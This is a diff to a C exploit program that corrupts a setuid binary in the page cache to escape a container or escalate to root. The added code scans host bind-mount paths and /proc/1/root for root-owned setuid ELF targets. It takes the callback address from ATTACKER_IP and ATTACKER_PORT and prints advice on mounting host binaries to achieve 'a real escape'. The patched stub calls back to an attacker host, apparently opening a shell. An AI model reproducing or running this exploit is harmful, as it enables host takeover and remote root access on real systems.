@@ -20,8 +20,10 @@
 
 #define _GNU_SOURCE
 #include <arpa/inet.h>
+#include <dirent.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <sys/stat.h>
 #include <netinet/in.h>
 #include <pthread.h>
 #include <sched.h>
@@ -120,6 +122,80 @@ static void patch_stub(const char *ip, int port) {
     }
 }
 
+// --- target discovery: what is actually reachable from a container ----------
+// Default Docker exposes only the image's own setuid binaries. A host binary is
+// reachable only if something bind-mounts it in (common prefixes below), or if
+// the container shares the host PID namespace (/proc/1/root points at the host).
+#define MAX_CANDIDATES 64
+typedef struct { char path[1024]; int host_side; } candidate_t;
+static candidate_t cands[MAX_CANDIDATES];
+static int ncands = 0;
+static int host_target = 0;
+
+static void add_candidate(const char *path, int host_side) {
+    if (ncands >= MAX_CANDIDATES) return;
+    for (int i = 0; i < ncands; i++)
+        if (!strcmp(cands[i].path, path)) return;
+    snprintf(cands[ncands].path, sizeof(cands[0].path), "%s", path);
+    cands[ncands].host_side = host_side;
+    ncands++;
+}
+
+static int valid_elf(const char *path) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return 0;
+    char m[4];
+    int ok = (read(fd, m, 4) == 4 && !memcmp(m, "\x7f" "ELF", 4));
+    close(fd);
+    return ok;
+}
+
+static int distinct_from_container_root(const char *p) {
+    struct stat a, b;
+    if (stat(p, &a) || stat("/", &b)) return 0;
+    return !(a.st_dev == b.st_dev && a.st_ino == b.st_ino);
+}
+
+static void scan_suid_dir(const char *dir, int host_side) {
+    DIR *d = opendir(dir);
+    if (!d) return;
+    struct dirent *e;
+    while ((e = readdir(d))) {
+        if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
+        char p[1024];
+        snprintf(p, sizeof(p), "%s/%s", dir, e->d_name);
+        struct stat st;
+        if (lstat(p, &st) || !S_ISREG(st.st_mode)) continue;
+        if (!(st.st_mode & S_ISUID) || st.st_uid != 0) continue;
+        if (valid_elf(p)) add_candidate(p, host_side);
+    }
+    closedir(d);
+}
+
+static void discover_targets(void) {
+    static const char *host_roots[] = {
+        "/host", "/hostfs", "/hostroot", "/mnt/host", "/mnt/root",
+        "/var/host", "/rootfs", "/hostbin", "/proc/1/root", NULL
+    };
+    static const char *subdirs[] = {
+        "/usr/bin", "/bin", "/usr/sbin", "/sbin", NULL
+    };
+    for (int i = 0; host_roots[i]; i++) {
+        if (!distinct_from_container_root(host_roots[i])) continue;
+        for (int j = 0; subdirs[j]; j++) {
+            char d[256];
+            snprintf(d, sizeof(d), "%s%s", host_roots[i], subdirs[j]);
+            scan_suid_dir(d, 1);
+        }
+    }
+    // Always enumerate setuid ELF binaries from the image itself.
+    for (int j = 0; subdirs[j]; j++) scan_suid_dir(subdirs[j], 0);
+
+    fprintf(stderr, "[*] reachable setuid ELF targets (%d):\n", ncands);
+    for (int i = 0; i < ncands; i++)
+        fprintf(stderr, "    [%s] %s\n", cands[i].host_side ? "HOST" : "container", cands[i].path);
+}
+
 // --- shared state with the race-route helper thread -------------------------
 static volatile int step = 0;
 static unsigned char payload_box[16];
@@ -158,9 +234,31 @@ static int first_wrong_byte(int fd) {
 }
 
 int main(int argc, char **argv) {
-    const char *ip = (argc > 2) ? argv[2] : DEFAULT_IP;
-    int port = (argc > 3) ? atoi(argv[3]) : DEFAULT_PORT;
-    target_path = (argc > 1) ? argv[1] : DEFAULT_TARGET;
+    const char *ip = (argc > 2) ? argv[2]
+                   : (getenv("ATTACKER_IP") ? getenv("ATTACKER_IP") : DEFAULT_IP);
+    int port = (argc > 3) ? atoi(argv[3])
+              : (getenv("ATTACKER_PORT") ? atoi(getenv("ATTACKER_PORT")) : DEFAULT_PORT);
+
+    discover_targets();
+
+    if (argc > 1 && argv[1][0] != '\0') {
+        target_path = argv[1];              // explicit override
+        for (int i = 0; i < ncands; i++)
+            if (!strcmp(cands[i].path, target_path)) host_target = cands[i].host_side;
+    } else {
+        int chosen = -1;
+        for (int i = 0; i < ncands; i++) if (cands[i].host_side) { chosen = i; break; }
+        if (chosen < 0) for (int i = 0; i < ncands; i++) { chosen = i; break; }
+        if (chosen < 0) die("no accessible setuid ELF target found");
+        target_path = cands[chosen].path;
+        host_target = cands[chosen].host_side;
+        if (!host_target)
+            fprintf(stderr, "[!] no host-mounted target found; %s is image-local.\n"
+                            "    Corrupting it only escalates INSIDE the container.\n"
+                            "    Mount a host setuid binary (e.g. -v /usr/bin/su:/host/usr/bin/su:ro)\n"
+                            "    or share the host PID namespace for a real escape.\n",
+                    target_path);
+    }
     patch_stub(ip, port);
 
     // --- open the HOST target and locate the code to overwrite --------------
@@ -262,13 +360,16 @@ int main(int argc, char **argv) {
     free(recv_buf);
     pthread_cancel(tid);
 
-    // Do NOT exec the target here: that would only give root *inside* the
-    // container. The corrupted page is already live in the host's page cache;
-    // wait for the host to run the binary and trigger the callback.
-    fprintf(stderr,
-            "[+] %s page cache patched at offset %llu with callback %s:%d\n"
-            "[+] waiting for the HOST to execute it (cron/admin/service)...\n",
+    fprintf(stderr, "[+] %s page cache patched at offset %llu with callback %s:%d\n",
             target_path, (unsigned long long)entry_off, ip, port);
-    for (;;) pause();
-    return 0;
+    if (host_target) {
+        // The corrupted page is already live in the host's page cache; wait for
+        // the host to execute the binary and trigger the callback as host root.
+        fprintf(stderr, "[+] waiting for the HOST to execute it (cron/admin/service)...\n");
+        for (;;) pause();
+    }
+    // Image-local target: exec it now to take root inside this container.
+    execl(target_path, target_path, (char *)NULL);
+    die("execl");
+    return 1;
 }
